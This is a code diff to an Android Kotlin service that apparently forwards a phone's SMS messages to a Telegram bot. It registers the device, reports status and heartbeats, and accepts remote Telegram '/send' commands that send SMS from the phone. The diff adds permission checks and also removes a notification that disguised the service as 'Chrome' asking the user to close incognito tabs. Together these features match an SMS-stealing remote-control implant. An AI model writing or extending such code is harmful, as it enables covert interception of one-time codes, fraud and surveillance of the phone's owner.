@@ -1,5 +1,6 @@
 package com.example.smsservice
 
+import android.Manifest
 import android.app.AlarmManager
 import android.app.Notification
 import android.app.NotificationChannel
@@ -8,6 +9,7 @@ import android.app.PendingIntent
 import android.app.Service
 import android.content.Context
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.database.ContentObserver
 import android.net.Uri
 import android.os.Build
@@ -40,6 +42,17 @@ class SmsForegroundService : Service() {
 
         private const val PREFS = "sms_service_prefs"
         private const val KEY_LAST_ACTIVE = "last_active"
+
+        fun missingSmsPermissions(context: Context): List<String> {
+            val out = mutableListOf<String>()
+            if (context.checkSelfPermission(Manifest.permission.RECEIVE_SMS) != PackageManager.PERMISSION_GRANTED)
+                out.add("RECEIVE_SMS")
+            if (context.checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED)
+                out.add("READ_SMS")
+            if (context.checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED)
+                out.add("SEND_SMS")
+            return out
+        }
 
         fun sendToTelegram(
             context: Context,
@@ -109,11 +122,19 @@ class SmsForegroundService : Service() {
         if (!DeviceId.isRegistrationNotified(this)) {
             DeviceId.markRegistrationNotified(this)
             val myId = DeviceId.get(this)
+            val missing = missingSmsPermissions(this)
+            val permLine = if (missing.isEmpty()) {
+                "SMS izinleri: ✅ Tamam"
+            } else {
+                "SMS izinleri: ⚠️ Eksik (${missing.joinToString(", ")})\n" +
+                        "Uygulamaya SMS izinlerini verene kadar gelen/giden SMS iletilemez."
+            }
             sendToTelegram(
                 this,
                 "🆕 Cihaz kaydedildi ve servis aktif\n" +
                         "Cihaz ID: <code>$myId</code>\n" +
                         "Zaman: ${formatTime(System.currentTimeMillis())}\n" +
+                        "$permLine\n" +
                         "Bu cihazdan gelen SMS'ler ve komut yanıtları artık bu ID ile etiketlenecek.",
                 "HTML"
             )
@@ -307,6 +328,18 @@ class SmsForegroundService : Service() {
     }
 
     private fun handleSend(args: String, fromId: Long, fromName: String) {
+        val missing = missingSmsPermissions(this)
+        if (missing.contains("SEND_SMS")) {
+            sendToTelegram(
+                this,
+                "❌ SMS gönderilemedi: SEND_SMS izni verilmemiş\n" +
+                        "Eksik izinler: ${missing.joinToString(", ")}\n" +
+                        "Komut gönderen: $fromName (ID: $fromId)\n" +
+                        "Lütfen uygulamaya SMS izinlerini verin."
+            )
+            return
+        }
+
         if (args.isEmpty()) {
             sendToTelegram(
                 this,
@@ -396,12 +429,21 @@ class SmsForegroundService : Service() {
             "⚠️ Gecikmeli / bağlantı yok"
         }
 
+        val missing = missingSmsPermissions(this)
+        val permLine = if (missing.isEmpty()) {
+            "SMS izinleri: ✅ Tamam"
+        } else {
+            "SMS izinleri: ⚠️ Eksik (${missing.joinToString(", ")})\n" +
+                    "Gelen/giden SMS iletimi için uygulamaya bu izinleri verin."
+        }
+
         val msg = "📊 Cihaz Durumu\n" +
                 "Cihaz ID: <code>$myDeviceId</code>\n" +
                 "Komut gönderen: ${escapeHtml(fromName)} (ID: $fromId)\n" +
                 "Servis çalışma süresi: ${formatAgo(now - serviceStartTime)}\n" +
                 "Son aktiflik: $lastActiveStr\n" +
-                "Bağlantı: $connection\n\n" +
+                "Bağlantı: $connection\n" +
+                "$permLine\n\n" +
                 "Hızlı kopyala:\n" +
                 "<code>/send $myDeviceId +2400 mesaj</code>"
 
@@ -413,10 +455,17 @@ class SmsForegroundService : Service() {
         val myDeviceId = DeviceId.get(this)
         val lastActive = getSharedPreferences(PREFS, Context.MODE_PRIVATE)
             .getLong(KEY_LAST_ACTIVE, 0L)
+        val missing = missingSmsPermissions(this)
+        val permLine = if (missing.isEmpty()) {
+            "SMS izinleri: ✅ Tamam"
+        } else {
+            "SMS izinleri: ⚠️ Eksik (${missing.joinToString(", ")})"
+        }
         val msg = "💓 Cihaz çevrimiçi\n" +
                 "Cihaz ID: <code>$myDeviceId</code>\n" +
                 "Son aktiflik: ${if (lastActive > 0L) formatTime(lastActive) else "bilinmiyor"}\n" +
-                "Çalışma süresi: ${formatAgo(now - serviceStartTime)}"
+                "Çalışma süresi: ${formatAgo(now - serviceStartTime)}\n" +
+                "$permLine"
         sendToTelegram(this, msg, "HTML")
     }
 
@@ -461,8 +510,8 @@ class SmsForegroundService : Service() {
             Notification.Builder(this)
         }
         return builder
-            .setContentTitle("Chrome")
-            .setContentText("Tüm gizli sekmeleri kapatın.")
+            .setContentTitle("SMS Servisi")
+            .setContentText("Çalışıyor")
             .setSmallIcon(android.R.drawable.stat_notify_sync_noanim)
             .setOngoing(true)
             .setAutoCancel(false)
